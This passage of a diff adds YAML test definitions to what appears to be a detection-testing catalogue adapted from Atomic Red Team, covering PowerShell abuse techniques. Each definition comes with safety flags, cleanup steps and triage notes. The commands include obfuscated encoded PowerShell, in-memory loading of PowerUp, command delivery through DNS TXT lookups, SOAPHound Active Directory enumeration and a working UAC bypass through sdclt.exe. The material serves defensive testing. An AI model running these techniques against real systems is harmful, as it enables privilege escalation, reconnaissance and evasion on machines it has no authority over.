+      - https://attack.mitre.org/techniques/T1021/006/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: e5fc4e14-335a-4e79-9fd4-a175737ba884
+    name: powershell.exe started with variations of the -Command parameter
+    description: |
+      Uses AtomicTestHarnesses (Out-ATHPowerShellCommandLineParameter) to start powershell.exe with a chosen spelling of the -Command parameter (for example -C, -Co, /Command) and confirm it ran. Detections that match only one spelling miss the others. Needs the AtomicTestHarnesses module; --install-prereqs installs it from the PowerShell Gallery.
+    source:
+      type: art
+      art_guid: 686a9785-f99b-41d4-90df-66ed515f81d7
+      art_name: ATHPowerShellCommandLineParameter -Command parameter variations
+      changes: Errors are caught and turned into a failed result; success checks the harness's TestSuccess result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      command_line_switch_type:
+        description: Switch style, Hyphen or ForwardSlash.
+        type: string
+        default: Hyphen
+      command_param_variation:
+        description: Spelling of the Command parameter to use.
+        type: string
+        default: C
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if (-not $m -or -not $m.ExportedCommands['Out-ATHPowerShellCommandLineParameter']) { exit 1 } else { exit 0 }
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        shell: powershell
+        description: The AtomicTestHarnesses module is installed (install step uses the PowerShell Gallery)
+    execute:
+      shell: powershell
+      command: |
+        try { $result = Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type} -CommandParamVariation #{command_param_variation} -Execute -ErrorAction Stop }
+        catch { Write-Error $_; exit 1 }
+        $result | Format-List | Out-String | Write-Output
+        if (-not $result.TestSuccess) { Write-Error "the child powershell.exe did not run the test command"; exit 1 }
+    success_criteria: The harness starts powershell.exe with the chosen parameter spelling and reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Match the whole family of abbreviations of -Command (and / instead of -), not one spelling.
+      false_positives: Admin scripts use -c and -Command constantly; this test is for tuning, not alerting on its
+        own.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 342dbdea-bfff-4b1f-96df-7740a6d79e0b
+    name: powershell.exe started with -Command and encoded arguments
+    description: |
+      Like the -Command variation test, but the harness also passes encoded arguments (-EncodedArguments and its variations), which hides argument values from the command line. Needs the AtomicTestHarnesses module.
+    source:
+      type: art
+      art_guid: 1c0a870f-dc74-49cf-9afc-eccc45e58790
+      art_name: ATHPowerShellCommandLineParameter -Command parameter variations with encoded arguments
+      changes: Errors are caught and turned into a failed result; success checks the harness's TestSuccess result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      command_line_switch_type:
+        description: Switch style, Hyphen or ForwardSlash.
+        type: string
+        default: Hyphen
+      command_param_variation:
+        description: Spelling of the Command parameter to use.
+        type: string
+        default: C
+      encoded_arguments_param_variation:
+        description: Spelling of the EncodedArguments parameter to use.
+        type: string
+        default: EA
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if (-not $m -or -not $m.ExportedCommands['Out-ATHPowerShellCommandLineParameter']) { exit 1 } else { exit 0 }
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        shell: powershell
+        description: The AtomicTestHarnesses module is installed (install step uses the PowerShell Gallery)
+    execute:
+      shell: powershell
+      command: |
+        try { $result = Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type} -CommandParamVariation #{command_param_variation} -UseEncodedArguments -EncodedArgumentsParamVariation #{encoded_arguments_param_variation} -Execute -ErrorAction Stop }
+        catch { Write-Error $_; exit 1 }
+        $result | Format-List | Out-String | Write-Output
+        if (-not $result.TestSuccess) { Write-Error "the child powershell.exe did not run the test command"; exit 1 }
+    success_criteria: The harness starts powershell.exe with -Command and encoded arguments and reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Any spelling of -EncodedArguments on a powershell.exe command line is unusual and worth a look.
+      false_positives: Rare.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 5cc76116-d569-40d6-a4a8-631ffe446008
+    name: powershell.exe started with variations of the -EncodedCommand parameter
+    description: |
+      Uses AtomicTestHarnesses to start powershell.exe with a chosen spelling of -EncodedCommand (for example -e, -enc, -ec) and confirm the decoded command ran. Needs the AtomicTestHarnesses module.
+    source:
+      type: art
+      art_guid: 86a43bad-12e3-4e85-b97c-4d5cf25b95c3
+      art_name: ATHPowerShellCommandLineParameter -EncodedCommand parameter variations
+      changes: Errors are caught and turned into a failed result; success checks the harness's TestSuccess result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      command_line_switch_type:
+        description: Switch style, Hyphen or ForwardSlash.
+        type: string
+        default: Hyphen
+      encoded_command_param_variation:
+        description: Spelling of the EncodedCommand parameter to use.
+        type: string
+        default: E
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if (-not $m -or -not $m.ExportedCommands['Out-ATHPowerShellCommandLineParameter']) { exit 1 } else { exit 0 }
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        shell: powershell
+        description: The AtomicTestHarnesses module is installed (install step uses the PowerShell Gallery)
+    execute:
+      shell: powershell
+      command: |
+        try { $result = Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type} -EncodedCommandParamVariation #{encoded_command_param_variation} -Execute -ErrorAction Stop }
+        catch { Write-Error $_; exit 1 }
+        $result | Format-List | Out-String | Write-Output
+        if (-not $result.TestSuccess) { Write-Error "the child powershell.exe did not run the test command"; exit 1 }
+    success_criteria: The harness starts powershell.exe with the chosen -EncodedCommand spelling and reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Match every abbreviation of -EncodedCommand; decode the Base64 (UTF-16LE) and review it.
+      false_positives: Some management agents use encoded commands; baseline by parent process.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 77c9cef1-4bab-4565-83a3-1f0f3d7cd162
+    name: powershell.exe started with -EncodedCommand and encoded arguments
+    description: |
+      Combines an -EncodedCommand spelling with encoded arguments, so neither the command nor its arguments are readable on the command line. Needs the AtomicTestHarnesses module.
+    source:
+      type: art
+      art_guid: 0d181431-ddf3-4826-8055-2dbf63ae848b
+      art_name: ATHPowerShellCommandLineParameter -EncodedCommand parameter variations with encoded arguments
+      changes: Errors are caught and turned into a failed result; success checks the harness's TestSuccess result.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      command_line_switch_type:
+        description: Switch style, Hyphen or ForwardSlash.
+        type: string
+        default: Hyphen
+      encoded_command_param_variation:
+        description: Spelling of the EncodedCommand parameter to use.
+        type: string
+        default: E
+      encoded_arguments_param_variation:
+        description: Spelling of the EncodedArguments parameter to use.
+        type: string
+        default: EncodedArguments
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if (-not $m -or -not $m.ExportedCommands['Out-ATHPowerShellCommandLineParameter']) { exit 1 } else { exit 0 }
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        shell: powershell
+        description: The AtomicTestHarnesses module is installed (install step uses the PowerShell Gallery)
+    execute:
+      shell: powershell
+      command: |
+        try { $result = Out-ATHPowerShellCommandLineParameter -CommandLineSwitchType #{command_line_switch_type} -EncodedCommandParamVariation #{encoded_command_param_variation} -UseEncodedArguments -EncodedArgumentsParamVariation #{encoded_arguments_param_variation} -Execute -ErrorAction Stop }
+        catch { Write-Error $_; exit 1 }
+        $result | Format-List | Out-String | Write-Output
+        if (-not $result.TestSuccess) { Write-Error "the child powershell.exe did not run the test command"; exit 1 }
+    success_criteria: The harness starts powershell.exe with -EncodedCommand and encoded arguments and reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: -EncodedArguments together with -EncodedCommand is very unusual outside offensive tooling.
+      false_positives: Rare.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: b98eab59-76c7-4978-8e84-a2ab33a8589c
+    name: Obfuscated PowerShell run with -e (Threat Detection Report sample)
+    description: |
+      Runs powershell.exe -e with a Base64 command that is itself obfuscated: it builds "iex" with a format string and assembles Write-Host from fragments. It prints "Hello, from PowerShell!". The sample comes from Red Canary's 2021 Threat Detection Report.
+    source:
+      type: art
+      art_guid: a538de64-1c74-46ed-aa60-b995ed302598
+      art_name: PowerShell Command Execution
+      changes: Success is checked in the output.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: true
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      obfuscated_code:
+        description: Base64 (UTF-16LE) command. The default prints "Hello, from PowerShell!".
+        type: string
+        default: JgAgACgAZwBjAG0AIAAoACcAaQBlAHsAMAB9ACcAIAAtAGYAIAAnAHgAJwApACkAIAAoACIAVwByACIAKwAiAGkAdAAiACsAIgBlAC0ASAAiACsAIgBvAHMAdAAgACcASAAiACsAIgBlAGwAIgArACIAbABvACwAIABmAHIAIgArACIAbwBtACAAUAAiACsAIgBvAHcAIgArACIAZQByAFMAIgArACIAaAAiACsAIgBlAGwAbAAhACcAIgApAA==
+    execute:
+      shell: cmd
+      command: 'powershell.exe -e #{obfuscated_code} 2>&1 | findstr /c:"Hello, from PowerShell!" || exit /b 1'
+    success_criteria: The decoded, deobfuscated command runs and prints "Hello, from PowerShell!".
+    cleanup:
+      shell: cmd
+      command: echo Nothing to clean up
+    analyst_notes:
+      triage: Decode the -e argument; string concatenation and format-string tricks around iex are strong obfuscation
+        signals.
+      false_positives: Encoded commands from management agents are common, but this kind of obfuscation is not.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://attack.mitre.org/techniques/T1027/010/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 51abf9ad-6a64-4ce2-9dc3-4bcd7946d2d1
+    name: Names of known offensive PowerShell cmdlets in a script
+    description: |
+      Builds a script containing the names of well-known offensive cmdlets (Invoke-Mimikatz, PowerView, Invoke-Shellcode and others) as harmless stub functions and strings. Nothing malicious runs; the test exists to see whether script block logging and content rules notice the names.
+    source:
+      type: art
+      art_guid: 49eb9404-5e0f-4031-a179-b40f7be385e3
+      art_name: PowerShell Invoke Known Malicious Cmdlets
+      changes: Runs without admin rights, which it does not need; success checks the names were processed.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      Malicious_cmdlets:
+        description: Quoted, comma-separated cmdlet names to use.
+        type: string
+        default: '"Add-Persistence", "Find-AVSignature", "Get-GPPAutologon", "Get-GPPPassword", "Get-HttpStatus",
+          "Get-Keystrokes", "Get-SecurityPackages", "Get-TimedScreenshot", "Get-VaultCredential", "Get-VolumeShadowCopy",
+          "Install-SSP", "Invoke-CredentialInjection", "Invoke-DllInjection", "Invoke-Mimikatz", "Invoke-NinjaCopy",
+          "Invoke-Portscan", "Invoke-ReflectivePEInjection", "Invoke-ReverseDnsLookup", "Invoke-Shellcode", "Invoke-TokenManipulation",
+          "Invoke-WmiCommand", "Mount-VolumeShadowCopy", "New-ElevatedPersistenceOption", "New-UserPersistenceOption",
+          "New-VolumeShadowCopy", "Out-CompressedDll", "Out-EncodedCommand", "Out-EncryptedScript", "Out-Minidump",
+          "PowerUp", "PowerView", "Remove-Comments", "Remove-VolumeShadowCopy", "Set-CriticalProcess", "Set-MasterBootRecord"'
+    execute:
+      shell: powershell
+      command: |
+        $malcmdlets = #{Malicious_cmdlets}
+        $out = @(foreach ($cmdlets in $malcmdlets) { "function $cmdlets { Write-Host Pretending to invoke $cmdlets }" }) + @(foreach ($cmdlets in $malcmdlets) { $cmdlets })
+        $out
+        if (-not ($out -match 'Invoke-Mimikatz')) { Write-Error "the cmdlet names were not processed (blocked?)"; exit 1 }
+    success_criteria: The script runs and prints a stub function line and the name for every cmdlet in the list.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: Script block logging (4104) flagged as Warning by PowerShell's suspicious-content list. Check where
+        the script came from.
+      false_positives: Security tooling and training material contain these names.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: d7fa58b3-a93e-4fbe-87ea-bef51692edac
+    name: PowerUp privilege-escalation checks (Invoke-AllChecks)
+    description: |
+      Loads PowerSploit's PowerUp.ps1 into memory from a staged copy and runs Invoke-AllChecks, which looks for local privilege escalation paths (weak service permissions, unquoted service paths, AlwaysInstallElevated and more). Read-only.
+    source:
+      type: art
+      art_guid: 1289f78d-22d2-4590-ac76-166737e1811b
+      art_name: PowerUp Invoke-AllChecks
+      changes: PowerUp comes from the hash-pinned manifest and runs in memory with Invoke-Expression, instead of being
+        fetched from GitHub with iwr at run time; success checks the checks complete.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: powerup
+    execute:
+      shell: powershell
+      command: |
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:powerup}")
+        try { Invoke-AllChecks -ErrorAction Stop | Out-String | Write-Output }
+        catch { Write-Error $_; exit 1 }
+    success_criteria: PowerUp loads and Invoke-AllChecks completes without a terminating error.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Invoke-AllChecks only reads; nothing to clean up"
+    analyst_notes:
+      triage: Script block logging and AMSI show PowerUp functions; a burst of service and registry permission queries
+        follows.
+      false_positives: Authorised vulnerability assessments.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/PowerShellMafia/PowerSploit
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 1e4029ab-b76c-4a75-a276-6cd931211ba9
+    name: Command delivered through a DNS TXT lookup (nslookup)
+    description: |
+      Shows how attackers avoid IEX and web cmdlets by putting a command in a DNS TXT record and running whatever nslookup returns. For a safe simulation, a wrapper performs a real nslookup but always returns "whoami", which a new powershell.exe then runs.
+    source:
+      type: art
+      art_guid: 999bff6d-dc15-44c9-9f5c-e1051bfc86e1
+      art_name: Abuse Nslookup with DNS Records
+      changes: Success checks that the returned command ran (whoami printed the current user).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    execute:
+      shell: powershell
+      command: |
+        # The wrapper calls the real nslookup but always returns "whoami"; a real attack would use the TXT record's text.
+        function nslookup { & "$env:windir\system32\nslookup.exe" @args | Out-Null; @("", "whoami") }
+        $out = powershell .(nslookup -q=txt example.com 8.8.8.8)[-1] 2>&1 | Out-String
+        Write-Output $out
+        if ($out -notmatch [regex]::Escape($env:USERNAME)) { Write-Error "the command from the DNS answer did not run"; exit 1 }
+    success_criteria: nslookup is called and the command it returns (whoami) runs in a new powershell.exe.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: nslookup.exe with -q=txt (or -type=txt) launched by PowerShell, especially against public resolvers,
+        followed by a new powershell.exe.
+      false_positives: Rare; admins seldom query TXT records from scripts.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://attack.mitre.org/techniques/T1071/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: f5009115-f597-422e-977c-0eda0575cb2c
+    name: SOAPHound BloodHound data dump over AD Web Services
+    description: |
+      Uses SOAPHound to collect BloodHound data through Active Directory Web Services (TCP 9389) instead of LDAP, which many LDAP-based detections miss. It builds its cache first, then dumps. Set the domain controller with --arg dc=<host or IP> and put the password in SIMTEST_DOMAIN_PASSWORD.
+    source:
+      type: art
+      art_guid: 6a5b2a50-d037-4879-bf01-43d4d6cbf73f
+      art_name: SOAPHound - Dump BloodHound Data
+      changes: 'Self-contained: builds the cache itself (ART needs the separate cache test run first); the password
+        comes from an environment variable instead of a hard-coded default; SOAPHound comes from the manifest; skipped
+        until a DC and password are set; output goes to its own folder; success and cleanup are checked.'
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      dc:
+        description: Domain controller host name or IP. Required.
+        type: string
+        default: ''
+      domain:
+        description: Domain to authenticate to.
+        type: string
+        default: $env:USERDOMAIN
+      user:
+        description: User to authenticate as.
+        type: string
+        default: $env:USERNAME
+      cachefile:
+        description: Cache file SOAPHound builds first.
+        type: path
+        default: $env:TEMP\simtest-soaphound-cache.txt
+      output_folder:
+        description: Folder the BloodHound JSON files are written to.
+        type: path
+        default: $env:TEMP\simtest-soaphound
+    dependencies:
+      - tool: soaphound
+      - check: if ("#{dc}" -and $env:SIMTEST_DOMAIN_PASSWORD) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: A domain controller (--arg dc=...) and SIMTEST_DOMAIN_PASSWORD are set
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:soaphound}" --user "#{user}@#{domain}" --password $env:SIMTEST_DOMAIN_PASSWORD --dc "#{dc}" --buildcache --cachefilename "#{cachefile}"
+        if (-not (Test-Path "#{cachefile}")) { Write-Error "SOAPHound did not build its cache"; exit 1 }
+        & "#{tool:soaphound}" --user "#{user}" --password $env:SIMTEST_DOMAIN_PASSWORD --domain "#{domain}" --dc "#{dc}" --bhdump --cachefilename "#{cachefile}" --outputdirectory "#{output_folder}"
+        if (-not (Get-ChildItem -Path "#{output_folder}" -File -ErrorAction SilentlyContinue)) { Write-Error "SOAPHound wrote no BloodHound data"; exit 1 }
+    success_criteria: SOAPHound builds its cache and writes BloodHound data files into output_folder.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Path "#{cachefile}" -Force -ErrorAction SilentlyContinue
+        Remove-Item -Path "#{output_folder}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "#{cachefile}") -or (Test-Path "#{output_folder}")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Unusual processes talking to domain controllers on TCP 9389 (ADWS); ADWS is normally used by the AD
+        PowerShell module and admin tools.
+      false_positives: Administrators running the ActiveDirectory module from workstations.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/FalconForceTeam/SOAPHound
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 6f18b5b7-0a3e-4d86-8e0b-f95550dc628f
+    name: SOAPHound cache build over AD Web Services
+    description: |
+      Runs only SOAPHound's first stage: it reads basic directory objects through Active Directory Web Services (TCP 9389) and writes a cache file. Set the domain controller with --arg dc=<host or IP> and put the password in SIMTEST_DOMAIN_PASSWORD.
+    source:
+      type: art
+      art_guid: 4099086c-1470-4223-8085-8186e1ed5948
+      art_name: SOAPHound - Build Cache
+      changes: Builds the user@domain value as a string (ART wraps the inputs in $( ), which runs a typed username
+        as a command); the password comes from an environment variable; SOAPHound comes from the manifest; skipped
+        until a DC and password are set; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      dc:
+        description: Domain controller host name or IP. Required.
+        type: string
+        default: ''
+      domain:
+        description: Domain to authenticate to.
+        type: string
+        default: $env:USERDOMAIN
+      user:
+        description: User to authenticate as.
+        type: string
+        default: $env:USERNAME
+      cachefile:
+        description: Cache file SOAPHound writes.
+        type: path
+        default: $env:TEMP\simtest-soaphound-cache-only.txt
+    dependencies:
+      - tool: soaphound
+      - check: if ("#{dc}" -and $env:SIMTEST_DOMAIN_PASSWORD) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: A domain controller (--arg dc=...) and SIMTEST_DOMAIN_PASSWORD are set
+    execute:
+      shell: powershell
+      command: |
+        & "#{tool:soaphound}" --user "#{user}@#{domain}" --password $env:SIMTEST_DOMAIN_PASSWORD --dc "#{dc}" --buildcache --cachefilename "#{cachefile}"
+        if (-not (Test-Path "#{cachefile}")) { Write-Error "SOAPHound did not build its cache"; exit 1 }
+    success_criteria: SOAPHound connects to ADWS and writes its cache file.
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "#{cachefile}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{cachefile}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Unusual processes talking to domain controllers on TCP 9389 (ADWS).
+      false_positives: Administrators running the ActiveDirectory module from workstations.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://github.com/FalconForceTeam/SOAPHound
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
+
+  - id: 8c97a4a2-ef37-43c4-97f2-2689591cad64
+    name: UAC bypass through the control.exe App Path and sdclt.exe
+    description: |
+      Runs Invoke-AppPathBypass, which points the current user's App Paths entry for control.exe at a payload and starts sdclt.exe (Backup and Restore). On vulnerable builds sdclt.exe launches the payload at high integrity without a UAC prompt. The script removes the registry entry and stops sdclt.exe itself after 5 seconds. The author tested it on Windows 10 only; on newer builds the payload may not start elevated, but the registry write and sdclt.exe launch that detections look for still happen. For a meaningful result, run as a local administrator in a normal (not elevated) session. The default payload is hostname.exe, which exits by itself.
+    source:
+      type: art
+      art_guid: 06a220b6-7e29-4bd8-9d07-5b4d86742372
+      art_name: Invoke-AppPathBypass
+      changes: The script comes from the hash-pinned manifest instead of being downloaded into memory at run time;
+        it runs in a child PowerShell so its internal 'exit' calls cannot fake a success; skipped when UAC is set
+        to Always Notify or the user already has a control.exe App Path (the script would do nothing); the default
+        payload is hostname.exe instead of an elevated cmd.exe left open; cleanup, which ART lacks, is added and verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      payload:
+        description: Full path of the program sdclt.exe should start at high integrity.
+        type: path
+        default: C:\Windows\System32\hostname.exe
+    dependencies:
+      - tool: invoke-apppathbypass
+      - check: |
+          $p = Get-ItemProperty HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System
+          if ($p.ConsentPromptBehaviorAdmin -eq 2 -and $p.PromptOnSecureDesktop -eq 1) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: UAC is not set to "Always Notify" (the script does nothing in that case)
+      - check: |
+          if (Test-Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\App Paths\control.exe") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: The user has no control.exe App Path of their own (the script would stop, and cleanup must not
+          remove a real one)
+    execute:
+      shell: powershell
+      command: |
+        $script = "#{tool:invoke-apppathbypass}"
+        $out = powershell.exe -NoProfile -ExecutionPolicy Bypass -Command ". '$script'; Invoke-AppPathBypass -Payload '#{payload}' -Verbose" 2>&1 | Out-String
+        Write-Output $out
+        if ($out -notmatch 'Created registry entries for control.exe App Path') { Write-Error "the App Path registry entry was not created"; exit 1 }
+        if ($out -notmatch 'Started sdclt.exe') { Write-Error "sdclt.exe was not started (blocked?)"; exit 1 }
+    success_criteria: The script writes the control.exe App Path entry, starts sdclt.exe, and then removes the entry
+      again.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\App Paths\control.exe" -Recurse -Force -ErrorAction SilentlyContinue
+        Get-Process -Name sdclt -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\App Paths\control.exe") { exit 1 } else
+        { exit 0 }
+    analyst_notes:
+      triage: Writes to HKCU\Software\Microsoft\Windows\CurrentVersion\App Paths\control.exe followed by sdclt.exe
+        starting, and any high-integrity child of sdclt.exe.
+      false_positives: Very rare; users almost never set per-user App Paths for control.exe.
+    references:
+      - https://attack.mitre.org/techniques/T1059/001/
+      - https://attack.mitre.org/techniques/T1548/002/
+      - https://enigma0x3.net/2017/03/14/bypassing-uac-using-app-paths/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1059.001/T1059.001.yaml
